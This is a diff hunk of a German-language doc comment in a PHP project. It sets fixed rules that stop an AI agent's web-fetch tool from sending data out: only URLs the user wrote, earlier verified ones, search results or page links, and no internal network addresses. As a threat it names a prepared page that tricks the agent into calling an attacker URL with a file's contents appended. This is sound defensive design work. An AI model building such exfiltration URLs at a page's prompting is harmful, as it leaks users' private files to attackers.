@@ -14,8 +14,8 @@ use Psr\Log\LoggerInterface;
  * (keine Formulare, kein POST, keine Anmeldung): Ein Agent, der Dateien liest und zugleich etwas ins Netz schicken kann, könnte Daten
  * hinaustragen. Darum diese festen Regeln, unabhängig von der Anweisung des Agenten:
  *
- * - **Keine selbst gebauten Adressen.** Ein Agent öffnet nur Adressen, die im Gespräch stehen (Nachrichten der Person, frühere Antworten),
- *   die die Suche geliefert hat oder die als Link auf einer gelesenen Seite stehen. So kann eine präparierte Seite ihn nicht dazu bringen,
+ * - **Keine selbst gebauten Adressen.** Ein Agent öffnet nur Adressen, die die Person geschrieben hat, die in früheren Antworten schon geprüft
+ *   waren, die die Suche geliefert hat oder die als Link auf einer gelesenen Seite stehen (seit 0.10.1 streng so, siehe Agentenlauf). So kann eine präparierte Seite ihn nicht dazu bringen,
  *   „https://boese.example/?d=<Inhalt einer Datei>“ aufzurufen. Bei „Nur bestimmte Seiten“ zusätzlich nur diese Seiten (mit Unterdomains)
  *   und ihre Startseiten.
  * - **Nichts Internes:** nur http/https auf Port 80/443, jede aufgelöste IP muss öffentlich sein (kein Heimnetz, Docker-Netz, Router,
